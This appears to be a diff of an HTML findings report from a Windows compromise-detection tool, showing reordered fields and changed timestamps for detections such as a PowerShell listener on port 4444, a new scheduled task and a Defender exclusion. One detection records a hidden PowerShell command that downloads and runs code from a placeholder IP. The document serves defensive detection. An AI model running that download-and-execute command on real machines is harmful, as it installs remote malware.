@@ -634,8 +634,8 @@
             <div><span class="label">OS</span><span class="value">Microsoft Windows 11 Pro</span></div>
             <div><span class="label">Build</span><span class="value">26100</span></div>
             <div><span class="label">Admin</span><span class="value">Yes</span></div>
-            <div><span class="label">Scan Time</span><span class="value">2026-12-16 22:02:25</span></div>
-            <div><span class="label">Duration</span><span class="value">2s</span></div>
+            <div><span class="label">Scan Time</span><span class="value">2026-12-17 07:51:54</span></div>
+            <div><span class="label">Duration</span><span class="value">0.5s</span></div>
             <div><span class="label">PowerShell</span><span class="value">7.6.11</span></div>
         </div>
 
@@ -673,11 +673,11 @@
                                         <div class="finding-details">
                     <button class="details-toggle" onclick="toggleDetails(this)">Show Technical Details</button>
                     <pre class="details-content" style="display:none;">{
-  &quot;LocalAddresses&quot;: &quot;0.0.0.0&quot;,
   &quot;Process&quot;: &quot;powershell.exe&quot;,
+  &quot;LocalAddresses&quot;: &quot;0.0.0.0&quot;,
   &quot;Port&quot;: 4444,
-  &quot;ProcessPath&quot;: &quot;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&quot;,
-  &quot;PID&quot;: 7312
+  &quot;PID&quot;: 7312,
+  &quot;ProcessPath&quot;: &quot;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&quot;
 }</pre>
                 </div>
                         <div class='finding-rule' title='Use these in config Suppressions as rule / key'>rule <code>AIH-NET-UNUSUAL-LISTENER</code> &middot; key <code>4444|powershell.exe</code></div>
@@ -709,13 +709,13 @@
                                         <div class="finding-details">
                     <button class="details-toggle" onclick="toggleDetails(this)">Show Technical Details</button>
                     <pre class="details-content" style="display:none;">{
+  &quot;ParentPID&quot;: 5120,
+  &quot;ParentName&quot;: &quot;WINWORD.EXE&quot;,
+  &quot;ChildName&quot;: &quot;powershell.exe&quot;,
+  &quot;ParentPath&quot;: &quot;C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE&quot;,
   &quot;ChildPath&quot;: &quot;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&quot;,
   &quot;ChildCommandLine&quot;: &quot;powershell.exe -nop -w hidden -c IEX ((New-Object Net.WebClient).DownloadString(&#39;http://203.0.113.24/a&#39;))&quot;,
-  &quot;ChildName&quot;: &quot;powershell.exe&quot;,
-  &quot;ChildPID&quot;: 7312,
-  &quot;ParentPath&quot;: &quot;C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE&quot;,
-  &quot;ParentName&quot;: &quot;WINWORD.EXE&quot;,
-  &quot;ParentPID&quot;: 5120
+  &quot;ChildPID&quot;: 7312
 }</pre>
                 </div>
                         <div class='finding-rule' title='Use these in config Suppressions as rule / key'>rule <code>AIH-PROC-SUSPICIOUS-CHAIN</code> &middot; key <code>WINWORD.EXE|powershell.exe</code></div>
@@ -734,11 +734,11 @@
                                         <div class="finding-details">
                     <button class="details-toggle" onclick="toggleDetails(this)">Show Technical Details</button>
                     <pre class="details-content" style="display:none;">{
-  &quot;VersionInfo&quot;: null,
-  &quot;PID&quot;: 8840,
   &quot;CommandLine&quot;: &quot;svc_upd.exe&quot;,
-  &quot;SignatureStatus&quot;: &quot;NotSigned&quot;,
+  &quot;VersionInfo&quot;: null,
   &quot;Path&quot;: &quot;C:\\Users\\REDACTED-USER\\AppData\\Local\\Temp\\svc_upd.exe&quot;,
+  &quot;SignatureStatus&quot;: &quot;NotSigned&quot;,
+  &quot;PID&quot;: 8840,
   &quot;TempDir&quot;: &quot;C:\\Users\\REDACTED-USER\\AppData\\Local\\Temp&quot;
 }</pre>
                 </div>
@@ -766,15 +766,15 @@
                         <span class='mitre-tags'><a class='mitre-badge' href='https://attack.mitre.org/techniques/T1053/005/' target='_blank' rel='noopener'>T1053.005</a></span>
                     </div>
                     <div class="finding-body">
-                        <p>Scheduled task '\Microsoft\Windows\UpdateCheck' was not present in the baseline from 2026-11-15 09:12:00 -05:00. Actions: 'C:\Users\Public\Libraries\updchk.exe -q'.</p>
+                        <p>Scheduled task '\Microsoft\Windows\UpdateCheck' was not present in the baseline from 2026-11-16 09:12:00 -05:00. Actions: 'C:\Users\Public\Libraries\updchk.exe -q'.</p>
                         <div class='finding-remediation'><span class='remediation-label'>Remediation:</span> If unexpected, disable it: <code class="ps-cmd" onclick="copyCmd(this)">Disable-ScheduledTask -TaskName 'UpdateCheck' -TaskPath '\Microsoft\Windows\'</code></div>
                                         <div class="finding-details">
                     <button class="details-toggle" onclick="toggleDetails(this)">Show Technical Details</button>
                     <pre class="details-content" style="display:none;">{
   &quot;TaskPath&quot;: &quot;\\Microsoft\\Windows\\&quot;,
-  &quot;Actions&quot;: &quot;C:\\Users\\Public\\Libraries\\updchk.exe -q&quot;,
-  &quot;BaselineDate&quot;: &quot;2026-11-15T09:12:00.0000000-05:00&quot;,
-  &quot;TaskName&quot;: &quot;UpdateCheck&quot;
+  &quot;TaskName&quot;: &quot;UpdateCheck&quot;,
+  &quot;BaselineDate&quot;: &quot;2026-11-16T09:12:00.0000000-05:00&quot;,
+  &quot;Actions&quot;: &quot;C:\\Users\\Public\\Libraries\\updchk.exe -q&quot;
 }</pre>
                 </div>
                         <div class='finding-rule' title='Use these in config Suppressions as rule / key'>rule <code>AIH-BASE-NEW-TASK</code> &middot; key <code>\Microsoft\Windows\UpdateCheck</code></div>
@@ -788,14 +788,14 @@
                         <span class='mitre-tags'><a class='mitre-badge' href='https://attack.mitre.org/techniques/T1562/001/' target='_blank' rel='noopener'>T1562.001</a></span>
                     </div>
                     <div class="finding-body">
-                        <p>Defender exclusion 'C:\Users\Public\Libraries' (Path) was not present in the baseline from 2026-11-15 09:12:00 -05:00. Attackers add exclusions to hide malware from scanning.</p>
+                        <p>Defender exclusion 'C:\Users\Public\Libraries' (Path) was not present in the baseline from 2026-11-16 09:12:00 -05:00. Attackers add exclusions to hide malware from scanning.</p>
                         <div class='finding-remediation'><span class='remediation-label'>Remediation:</span> If you didn't add it, remove it: <code class="ps-cmd" onclick="copyCmd(this)">Remove-MpPreference -ExclusionPath 'C:\Users\Public\Libraries'</code></div>
                                         <div class="finding-details">
                     <button class="details-toggle" onclick="toggleDetails(this)">Show Technical Details</button>
                     <pre class="details-content" style="display:none;">{
-  &quot;BaselineDate&quot;: &quot;2026-11-15T09:12:00.0000000-05:00&quot;,
   &quot;ExclusionType&quot;: &quot;Path&quot;,
-  &quot;Value&quot;: &quot;C:\\Users\\Public\\Libraries&quot;
+  &quot;Value&quot;: &quot;C:\\Users\\Public\\Libraries&quot;,
+  &quot;BaselineDate&quot;: &quot;2026-11-16T09:12:00.0000000-05:00&quot;
 }</pre>
                 </div>
                         <div class='finding-rule' title='Use these in config Suppressions as rule / key'>rule <code>AIH-BASE-NEW-EXCLUSION</code> &middot; key <code>Path|C:\Users\Public\Libraries</code></div>
@@ -854,8 +854,8 @@
                                         <div class="finding-details">
                     <button class="details-toggle" onclick="toggleDetails(this)">Show Technical Details</button>
                     <pre class="details-content" style="display:none;">{
-  &quot;ExclusionType&quot;: &quot;Path&quot;,
-  &quot;Value&quot;: &quot;C:\\Users\\Public\\Libraries&quot;
+  &quot;Value&quot;: &quot;C:\\Users\\Public\\Libraries&quot;,
+  &quot;ExclusionType&quot;: &quot;Path&quot;
 }</pre>
                 </div>
                         <div class='finding-rule' title='Use these in config Suppressions as rule / key'>rule <code>AIH-FS-DEFENDER-EXCLUSION-PATH</code> &middot; key <code>C:\Users\Public\Libraries</code></div>
@@ -934,7 +934,7 @@
         </div>
 
         <div class="report-footer">
-            <p><strong>Am I Hacked?</strong> v0.7.0 &mdash; 2026-12-16 22:02:25</p>
+            <p><strong>Am I Hacked?</strong> v0.7.0 &mdash; 2026-12-17 07:51:54</p>
             <p>This report is a point-in-time assessment. It does not guarantee security.</p>
             <p style="margin-top:0.5rem;"><a href="https://github.com/TMHSDigital/Am-I-Hacked">github.com/TMHSDigital/Am-I-Hacked</a></p>
         </div>
